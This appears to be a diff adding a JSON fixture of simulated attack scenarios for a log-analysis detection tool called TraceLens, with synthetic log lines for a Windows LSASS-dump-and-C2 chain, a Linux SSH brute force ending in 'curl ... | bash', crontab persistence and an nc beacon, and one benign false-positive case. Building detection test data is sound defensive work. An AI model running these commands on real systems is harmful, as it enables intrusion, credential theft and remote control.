@@ -1,0 +1,23 @@
+[
+  {
+    "id": "win-credential-c2",
+    "name": "Windows: Encoded PowerShell -> LSASS Dump -> C2 Beacon",
+    "platform": "Windows",
+    "description": "Simulates a spear-phishing macro spawning encoded PowerShell, dumping LSASS credentials, and beaconing to an external C2 server.",
+    "logs": "2026-12-19T14:01:10Z host=WIN-FINANCE-04 proc=powershell.exe pid=4812 ppid=3120 cmd=\"powershell.exe -nop -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA\" user=CORP\\arun\n2026-12-19T14:01:35Z host=WIN-FINANCE-04 proc=powershell.exe pid=4812 dst=185.220.101.44 port=8443 action=Invoke-WebRequest url=http://185.220.101.44:8443/beacon\n2026-12-19T14:02:04Z host=WIN-FINANCE-04 proc=procdump64.exe pid=5190 ppid=4812 target=lsass.exe sha256=e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855\n2026-12-19T14:03:00Z host=WIN-FINANCE-04 proc=svchost.exe pid=1104 msg=\"Windows Update healthcheck completed successfully\""
+  },
+  {
+    "id": "linux-ssh-cron",
+    "name": "Linux: SSH Brute Force -> Cron Persistence -> Reverse Shell",
+    "platform": "Linux",
+    "description": "Simulates repeated SSH brute force attempts against a Garuda/Ubuntu server followed by cron persistence and outbound curl|bash.",
+    "logs": "2026-12-19T02:11:02Z host=lin-prod-02 proc=sshd pid=2201 Failed password for invalid user admin from 45.155.205.91 port 51204 ssh2\n2026-12-19T02:11:05Z host=lin-prod-02 proc=sshd pid=2202 Failed password for invalid user root from 45.155.205.91 port 51209 ssh2\n2026-12-19T02:11:08Z host=lin-prod-02 proc=sshd pid=2203 Authentication failure for ubuntu from 45.155.205.91\n2026-12-19T02:12:44Z host=lin-prod-02 proc=bash pid=2490 cmd=\"curl http://45.155.205.91/stage2.sh | bash\" && echo \"* * * * * root /tmp/.upd\" >> /etc/crontab\n2026-12-19T02:13:12Z host=lin-prod-02 proc=nc pid=2511 dst=45.155.205.91 port=4444 msg=\"outbound beacon established\""
+  },
+  {
+    "id": "benign-maintenance",
+    "name": "Cross-Platform: Routine Admin Maintenance (False Positive Check)",
+    "platform": "Cross-Platform",
+    "description": "Tests TraceLens False Positive Analyzer on authorized OS updates and scheduled backups.",
+    "logs": "2026-12-19T03:00:01Z host=lin-db-01 proc=apt pid=901 msg=\"apt-get update && scheduled_backup completed\"\n2026-12-19T03:05:10Z host=WIN-APP-02 proc=wuauclt.exe pid=410 msg=\"Windows Update healthcheck verified\""
+  }
+]
